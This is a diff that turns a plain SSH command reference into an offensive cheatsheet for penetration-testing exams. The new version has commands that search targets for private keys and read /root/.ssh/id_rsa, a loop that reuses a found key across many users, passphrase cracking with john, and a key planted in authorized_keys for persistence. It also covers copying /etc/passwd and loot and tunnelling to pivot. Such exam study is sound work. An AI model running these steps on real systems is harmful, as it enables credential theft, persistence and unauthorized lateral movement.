@@ -1,84 +1,148 @@
-# Key Commands for SSH
+# SSH — Cheatsheet
 
-## SSH
+SSH shows up in three roles during a test: **getting in** (with found passwords or keys), **moving files** (scp/sftp), and **tunnelling** (port forwarding for pivoting). This sheet covers all three.
 
-```bash
-# Basic connection (default port 22)
-ssh mark@10.112.171.131
+Related: [[credentials]] (cracking key passphrases) · [[file_transfers]] · [[pivoting]] · [[post_exploitation]] (SSH-key persistence)
 
-# Connect on a non-standard port (-p specifies port)
-ssh -p 2222 mark@10.112.171.131
+---
 
-# Use a specific private key (-i = identity file)
-# Useful when the server uses key-based auth instead of a password
-ssh -i ~/.ssh/custom_key mark@10.112.171.131
-
-# Jump through a bastion/jump host to reach an internal server
-# Bastion = a publicly accessible host used as a gateway to internal network
-ssh -J bastion.example.com mark@internal-server
-
-# Local port forwarding: forwards a port on YOUR machine to a port on the remote machine
-# Here: localhost:8080 → remote:80  (useful to access a web server behind a firewall)
-ssh -L 8080:localhost:80 mark@10.112.171.131
-# Then browse to http://localhost:8080 on your machine
-
-# Dynamic port forwarding: turns SSH into a SOCKS5 proxy
-# Route traffic through the remote host (useful with proxychains for pivoting)
-ssh -D 9050 mark@10.112.171.131
-# Pair with: proxychains nmap ... or configure browser to use SOCKS5 127.0.0.1:9050
-
-# Run a single command without an interactive shell
-# Great for quick enumeration
-ssh mark@10.112.171.131 "cat /etc/passwd"
-ssh mark@10.112.171.131 "id; whoami; hostname"
-
-# Verbose mode: useful for debugging connection issues
-ssh -v mark@10.112.171.131   # -vv or -vvv for even more detail
-
-# Disable strict host key checking (useful in labs, never in production)
-ssh -o StrictHostKeyChecking=no mark@10.112.171.131
-```
-
-## Secure File Transfer Protocol (SFTP)
+## Connecting
 
 ```bash
-# Connect to remote host
-sftp mark@10.112.171.131
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+ssh mark@10.10.10.10                       # default port 22
+ssh -p 2222 mark@10.10.10.10               # non-standard port (lowercase -p)
+ssh -i id_rsa mark@10.10.10.10             # key-based login (-i = identity file)
+ssh mark@10.10.10.10 "id; hostname"        # run commands without an interactive shell
+ssh -v mark@10.10.10.10                    # debug a failing login (-vv / -vvv for more)
 
-# Connect on a non-standard port
-sftp -P 2222 mark@10.112.171.131   # Note: capital -P, unlike ssh's lowercase -p
-
-# Once inside the SFTP shell:
-ls                        # list remote directory
-lls                       # list LOCAL directory (l prefix = local)
-pwd                       # remote working directory
-lpwd                      # local working directory
-cd /home/mark             # change remote directory
-lcd ~/Downloads           # change local directory
-get remotefile.txt        # download file to local machine
-get -r remotefolder/      # download entire folder recursively
-put localfile.txt         # upload file to remote machine
-put -r localfolder/       # upload entire folder
-mkdir newfolder           # make directory on remote
-rm remotefile.txt         # delete remote file
-exit                      # quit SFTP
+# Lab conveniences — skip host-key prompts (never on real infrastructure you care about)
+ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null mark@10.10.10.10
 ```
 
-## Secure Copy Protocol (SCP)
+---
+
+## Using a Found Private Key
+
+If you can read another user's `.ssh` directory — e.g. `/home/user/.ssh/id_rsa` or `/root/.ssh/id_rsa` — you can usually log in as them **from your own box**.
 
 ```bash
-# Copy file FROM remote TO local
-scp mark@10.112.171.131:/home/mark/archive.tar.gz ~/
-
-# Copy file FROM local TO remote
-scp backup.tar.bz2 mark@10.112.171.131:/home/mark/
-
-# Copy an entire directory recursively (-r)
-scp -r mark@10.112.171.131:/home/mark/docs/ ~/loot/
-
-# Use a non-standard port (-P, capital P like SFTP)
-scp -P 2222 mark@10.112.171.131:/etc/passwd ~/passwd.txt
-
-# Use a specific private key
-scp -i ~/.ssh/custom_key mark@10.112.171.131:/home/mark/flag.txt ~/
+# ── TARGET MACHINE — find and read keys ───────────────────────
+find / \( -name "id_rsa" -o -name "id_ecdsa" -o -name "id_ed25519" \) 2>/dev/null
+cat /root/.ssh/id_rsa              # copy the WHOLE thing, BEGIN and END lines included
 ```
+
+```bash
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+vim id_rsa                         # paste the key, save
+chmod 600 id_rsa                   # REQUIRED — see below
+ssh -i id_rsa root@10.10.10.10
+```
+
+> **Why `chmod 600`?** SSH refuses private keys that other users could read ("UNPROTECTED PRIVATE KEY FILE!" / "bad permissions"). `600` = read/write for you only.
+
+**Test the key everywhere.** A key often works for more than one account or host:
+
+```bash
+for u in root admin $(cat users.txt); do ssh -i id_rsa -o BatchMode=yes $u@10.10.10.10 id 2>/dev/null && echo "[+] $u"; done
+ssh -i id_rsa user@<internal-host>          # other hosts from known_hosts / ~/.ssh/config
+```
+
+### Troubleshooting a key that "should" work
+
+|Symptom|Likely cause|Fix|
+|---|---|---|
+|`UNPROTECTED PRIVATE KEY FILE`|Key permissions too open|`chmod 600 id_rsa`|
+|`Enter passphrase for key`|Key is encrypted|`ssh2john id_rsa > h && john h` → [[credentials]]|
+|`invalid format` / `error in libcrypto`|Broken copy-paste (missing line break at the end, Windows line endings)|Re-copy; ensure a newline after `-----END…-----`; `dos2unix id_rsa`|
+|`Permission denied (publickey)`|Wrong user, or key isn't in that user's `authorized_keys`|Check the comment at the end of the matching `.pub` / try other users|
+|`no matching host key type` / old `ssh-rsa` refused|Old server, modern client|`ssh -o HostKeyAlgorithms=+ssh-rsa -o PubkeyAcceptedAlgorithms=+ssh-rsa -i id_rsa user@host`|
+
+---
+
+## Planting Your Own Key (persistence)
+
+Once you have a shell as a user, append **your** public key to their `~/.ssh/authorized_keys` and log in cleanly from then on.
+
+```bash
+# ── ATTACKER MACHINE ──
+ssh-keygen -t ed25519 -f key -N ''           # creates key (private) + key.pub (public)
+cat key.pub
+
+# ── TARGET MACHINE — as that user ──
+mkdir -p ~/.ssh && chmod 700 ~/.ssh
+echo 'ssh-ed25519 AAAA... kali@kali' >> ~/.ssh/authorized_keys && chmod 600 ~/.ssh/authorized_keys
+
+# ── ATTACKER MACHINE ──
+ssh -i key user@10.10.10.10
+```
+
+Why it only works for a user you already control, and cleanup notes → [[post_exploitation]] §5.
+
+---
+
+## File Transfer over SSH
+
+Needs valid SSH credentials. Other methods (HTTP, SMB, base64) → [[file_transfers]].
+
+### SCP
+
+```bash
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+scp linpeas.sh user@10.10.10.10:/tmp/linpeas.sh        # local → remote (upload)
+scp user@10.10.10.10:/etc/passwd ./passwd              # remote → local (download)
+scp -r user@10.10.10.10:/home/user/docs/ ./loot/       # whole directory
+scp -P 2222 -i id_rsa file user@10.10.10.10:/tmp/      # CAPITAL -P for port with scp
+```
+
+The remote side always looks like `user@host:/path`. Whichever side comes **first** is the source.
+
+### SFTP (interactive)
+
+```bash
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+sftp user@10.10.10.10
+sftp -P 2222 user@10.10.10.10          # capital -P, like scp
+```
+
+```
+# ── inside sftp> ──
+ls / lls            remote / LOCAL listing   (l prefix = local)
+cd / lcd            change remote / local dir
+get file            download        get -r dir/   download folder
+put file            upload          put -r dir/   upload folder
+exit
+```
+
+---
+
+## Tunnelling (pivoting basics)
+
+Full pivoting workflows (Ligolo-ng, Chisel, double pivots) → [[pivoting]].
+
+```bash
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+# Local forward: YOUR port 8080 → a service the target can reach (here: its own port 80)
+ssh -L 8080:127.0.0.1:80 user@10.10.10.10            # browse http://127.0.0.1:8080
+
+# Local forward to a DIFFERENT internal host
+ssh -L 3389:172.16.5.10:3389 user@10.10.10.10        # xfreerdp /v:127.0.0.1
+
+# Dynamic: SOCKS proxy through the target → use with proxychains
+ssh -D 1080 user@10.10.10.10                          # proxychains.conf: socks5 127.0.0.1 1080
+
+# Jump host: reach an internal SSH server through a bastion
+ssh -J user@10.10.10.10 user2@172.16.5.20
+
+# -N = no shell, just the tunnel;  -f = background it
+ssh -N -f -L 8080:127.0.0.1:80 user@10.10.10.10
+```
+
+---
+
+## Exam Tips (CPTS / OSCP)
+
+- **A found key beats a cracked password** — no wordlist needed. `chmod 600` and try it against every user.
+- **Plant your key early** on any box you'll come back to — exploits that crashed once will crash again.
+- **`-p` for ssh, `-P` for scp/sftp** — the classic typo.
+- **`ssh -L` to a 127.0.0.1-only service** is often the quickest way to reach an internal admin panel or DB.
